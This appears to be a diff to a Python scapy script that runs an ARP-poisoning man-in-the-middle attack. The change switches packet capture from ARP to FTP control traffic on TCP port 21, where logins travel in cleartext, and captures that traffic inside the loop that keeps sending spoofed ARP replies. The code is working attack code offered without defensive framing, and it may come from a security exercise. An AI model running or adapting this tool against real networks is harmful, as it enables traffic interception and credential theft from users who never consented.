@@ -4,7 +4,6 @@ from scapy.all import conf, get_if_addr, get_if_hwaddr, sniff, ARP, Ether, sendp
 import argparse
 import ipaddress
 import re
-import time
 
 def parse_arguments():
     parser = argparse.ArgumentParser(
@@ -63,14 +62,12 @@ def restore_arp(args, interface):
     send_arp_packet(packet_to_target, interface)
 
 def capture_packets(interface):
-    print(f"Listening on {interface}...")
-
     sniff(
         iface=interface,
-        filter="arp",
+        filter="tcp port 21",
         prn=lambda packet: packet.show(),
         store=False,
-        timeout=30
+        timeout=2
     )
 
 def main():
@@ -95,12 +92,12 @@ def main():
     packet_to_src.show()
     packet_to_target.show()
 
-    print("Sending ARP replies. Press Ctrl+C to restore the ARP tables.")
+    print("Sending ARP replies and capturing FTP control traffic. Press Ctrl+C to restore the ARP tables.")
     try:
         while True:
             send_arp_packet(packet_to_src, interface)
             send_arp_packet(packet_to_target, interface)
-            time.sleep(2)
+            capture_packets(interface)
     except KeyboardInterrupt:
         print("\nStopping ARP poisoning.")
     finally:
